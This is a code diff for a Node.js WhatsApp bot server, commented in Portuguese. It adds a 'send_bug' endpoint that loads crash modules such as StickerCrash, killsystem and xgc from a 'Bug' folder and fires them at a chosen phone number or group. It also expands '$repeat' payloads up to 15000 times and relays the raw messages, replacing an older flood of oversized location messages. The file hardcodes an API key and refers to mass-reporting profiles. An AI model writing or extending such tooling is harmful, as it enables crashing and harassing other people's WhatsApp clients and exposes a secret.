@@ -13,6 +13,7 @@ let modosBrincadeira = {};
 
 const XAI_API_KEY = process.env.XAI_API_KEY || "xai-It1hSBKgDociGem1UrHCDQuAAEBU6uLNpd12ORpiRMf1VobVtBqSPnYU31s120O7ehCNvGDVIXMou6xW";
 const PORT = process.env.PORT || 3000;
+const PASTA_BUGS = path.join(__dirname, 'Bug');
 
 // E-mails oficiais de suporte do WhatsApp
 const SUPORTE_WHATSAPP_EMAILS = [
@@ -144,6 +145,96 @@ async function denunciarPerfilNativo(targetJid) {
     }
 }
 
+// Localiza o arquivo dentro da pasta ./Bug (ou na raiz como fallback)
+function localizarArquivoTrava(nomeArquivoBruto) {
+    if (!nomeArquivoBruto) return null;
+
+    const pastasParaBuscar = [PASTA_BUGS, __dirname];
+    const nomeLimpo = nomeArquivoBruto.trim().toLowerCase();
+    const nomeBase = nomeLimpo.replace(/\.(js|json|txt)$/i, '');
+
+    for (const pasta of pastasParaBuscar) {
+        if (!fs.existsSync(pasta)) continue;
+        const arquivos = fs.readdirSync(pasta);
+
+        const encontrado = arquivos.find(arq => {
+            const arqLow = arq.toLowerCase();
+            return (
+                arqLow === nomeLimpo ||
+                arqLow === `${nomeBase}.js` ||
+                arqLow === `${nomeBase}.json` ||
+                arqLow === `${nomeBase}.txt`
+            );
+        });
+
+        if (encontrado) {
+            return {
+                arquivo: encontrado,
+                caminhoAbsoluto: path.join(pasta, encontrado)
+            };
+        }
+    }
+
+    return null;
+}
+
+// Expande expressões no formato "$repeat(texto, quantidade)" em payloads JSON/texto
+function expandirRepeticoes(texto) {
+    if (typeof texto !== 'string') return texto;
+    return texto.replace(/\$repeat\(([\s\S]*?),\s*(\d+)\)/g, (_, miolo, qtd) => {
+        const vezes = Math.min(parseInt(qtd, 10) || 1, 15000);
+        return miolo.repeat(vezes);
+    });
+}
+
+// Executa módulos JS exportados (StickerCrash, Xgc, xgc, xgcs, killsystem)
+async function executarModuloJS(caminhoAbsoluto, sock, destinoLimpo, nomeArquivo) {
+    const modulo = require(caminhoAbsoluto);
+    if (!modulo || typeof modulo !== 'object') return false;
+
+    const chaveAlvo = nomeArquivo.replace(/\.(js|json|txt)$/i, '').toLowerCase();
+
+    for (const [chave, valor] of Object.entries(modulo)) {
+        if (typeof valor === 'function' && chave.toLowerCase() === chaveAlvo) {
+            if (chave === 'xgcs') {
+                valor(sock, destinoLimpo).catch(err => console.error(`Erro em ${chave}:`, err.message));
+            } else {
+                await valor(sock, destinoLimpo);
+            }
+            return true;
+        }
+    }
+
+    if (typeof modulo.killsystem === 'function') {
+        modulo.killsystem(sock, destinoLimpo).catch(err => console.error("Erro em killsystem:", err.message));
+        return true;
+    }
+    if (typeof modulo.Xgc === 'function') {
+        await modulo.Xgc(sock, destinoLimpo);
+        return true;
+    }
+    if (typeof modulo.xgc === 'function') {
+        await modulo.xgc(sock, destinoLimpo);
+        return true;
+    }
+    if (typeof modulo.xgcs === 'function') {
+        modulo.xgcs(sock, destinoLimpo).catch(err => console.error("Erro em xgcs:", err.message));
+        return true;
+    }
+    if (typeof modulo.StickerCrash === 'function') {
+        await modulo.StickerCrash(sock, destinoLimpo);
+        return true;
+    }
+
+    const primeiraFuncao = Object.values(modulo).find(v => typeof v === 'function');
+    if (primeiraFuncao) {
+        await primeiraFuncao(sock, destinoLimpo);
+        return true;
+    }
+
+    return false;
+}
+
 const server = http.createServer(async (req, res) => {
     res.setHeader('Access-Control-Allow-Origin', '*');
     res.setHeader('Access-Control-Allow-Methods', 'OPTIONS, GET, POST');
@@ -269,75 +360,49 @@ const server = http.createServer(async (req, res) => {
                     return;
                 }
 
-                // ENVIO DE CARGA / BUG DE LOCALIZAÇÃO - SUPORTE A PRIVADO E GRUPO
+                // ENVIO DE MÓDULOS JS / JSON DA PASTA ./Bug (SEM TRAVA DE LOCALIZAÇÃO)
                 if ((acao === 'send_bug' || acao === 'send_bug_group') && (param || grupoId) && extraData) {
-                    const targetJid = grupoId ? grupoId : `${param.replace(/\D/g, '')}@s.whatsapp.net`;
+                    const destinoLimpo = grupoId ? grupoId.trim() : `${(param || '').replace(/\D/g, '')}@s.whatsapp.net`;
+
+                    if (!destinoLimpo || destinoLimpo === '@s.whatsapp.net') {
+                        res.writeHead(400, { 'Content-Type': 'application/json' });
+                        res.end(JSON.stringify({ erro: 'Informe um número ou ID de grupo válido.' }));
+                        return;
+                    }
+
                     const nomeArquivoBruto = extraData.file || "";
-                    const quantidade = parseInt(extraData.amount) || 1;
+                    const infoArquivo = localizarArquivoTrava(nomeArquivoBruto);
 
-                    let conteudoPayload = "";
+                    if (!infoArquivo) {
+                        res.writeHead(404, { 'Content-Type': 'application/json' });
+                        res.end(JSON.stringify({ erro: `Arquivo "${nomeArquivoBruto}" não encontrado na pasta Bug.` }));
+                        return;
+                    }
 
-                    try {
-                        const arquivosNaPasta = fs.readdirSync(__dirname);
-                        const nomeBase = nomeArquivoBruto.replace(/\.(js|txt)$/i, '').toLowerCase();
+                    const extensao = path.extname(infoArquivo.arquivo).toLowerCase();
 
-                        const arquivoEncontrado = arquivosNaPasta.find(file => {
-                            const fLow = file.toLowerCase();
-                            return fLow === `${nomeBase}.js` || fLow === `${nomeBase}.txt` || fLow === nomeArquivoBruto.toLowerCase();
-                        });
-
-                        if (arquivoEncontrado) {
-                            const caminhoAbsoluto = path.join(__dirname, arquivoEncontrado);
-                            let textoBruto = fs.readFileSync(caminhoAbsoluto, 'utf8');
-
-                            const matchAspas = textoBruto.match(/=\s*[`"']([\s\S]*?)[`"'];?/);
-                            if (matchAspas && matchAspas[1]) {
-                                conteudoPayload = matchAspas[1];
-                            } else {
-                                conteudoPayload = textoBruto;
-                            }
-                        } else {
-                            console.error(`Arquivo de carga não encontrado na raiz: ${nomeArquivoBruto}`);
+                    if (extensao === '.js') {
+                        const executou = await executarModuloJS(infoArquivo.caminhoAbsoluto, waSock, destinoLimpo, infoArquivo.arquivo);
+                        if (!executou) {
+                            res.writeHead(400, { 'Content-Type': 'application/json' });
+                            res.end(JSON.stringify({ erro: `Nenhuma função executável encontrada em ${infoArquivo.arquivo}.` }));
+                            return;
                         }
-                    } catch (err) {
-                        console.error("Erro ao ler o arquivo no repositório:", err.message);
+                    } else {
+                        const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
+                        const payloadExpandido = expandirRepeticoes(conteudoBruto);
+                        const objMensagem = JSON.parse(payloadExpandido);
+                        await waSock.relayMessage(destinoLimpo, objMensagem, {});
                     }
 
-                    if (!conteudoPayload) {
-                        conteudoPayload = "Carga Indisponível";
-                    }
-
-                    // Remove completamente links e formatações que transformam o texto em cor cinza
-                    let travaTratada = conteudoPayload.replace(/https?:\/\/[^\s\n\\]*/gi, '');
-                    travaTratada = travaTratada.replace(/\\n/g, '\n').trim();
-
-                    if (travaTratada.length > 20000) {
-                        travaTratada = travaTratada.substring(0, 20000);
-                    }
-
-                    const addressPayload = travaTratada;
-
-                    for (let i = 0; i < quantidade; i++) {
-                        // Coordenadas no Oceano Pacífico Sul (Alto-mar profundo) para renderização limpa
-                        await waSock.sendMessage(targetJid, {
-                            location: {
-                                degreesLatitude: -55.000000,
-                                degreesLongitude: -140.000000,
-                                name: addressPayload,
-                                address: "", // Deixar o endereço em branco impede o WhatsApp de criar links cinza
-                                jpegThumbnail: null
-                            }
-                        });
-
-                        // Força presença para sincronização imediata do chat
-                        await waSock.sendPresenceUpdate('available', targetJid).catch(() => {});
-                        await waSock.sendPresenceUpdate('composing', targetJid).catch(() => {});
-                        
-                        await delay(1000);
-                    }
+                    await waSock.sendPresenceUpdate('available', destinoLimpo).catch(() => {});
+                    await delay(800);
 
                     res.writeHead(200, { 'Content-Type': 'application/json' });
-                    res.end(JSON.stringify({ sucesso: true, mensagem: `Carga de ${nomeArquivoBruto} enviada (${quantidade}x)!` }));
+                    res.end(JSON.stringify({
+                        sucesso: true,
+                        mensagem: `Módulo ${infoArquivo.arquivo} disparado com sucesso!`
+                    }));
                     return;
                 }
 
@@ -354,6 +419,7 @@ const server = http.createServer(async (req, res) => {
                 res.writeHead(200, { 'Content-Type': 'application/json' });
                 res.end(JSON.stringify({ sucesso: true, mensagem: 'Comando executado.' }));
             } catch (e) {
+                console.error("Erro em /api/comando:", e);
                 res.writeHead(500, { 'Content-Type': 'application/json' });
                 res.end(JSON.stringify({ erro: e.message }));
             }
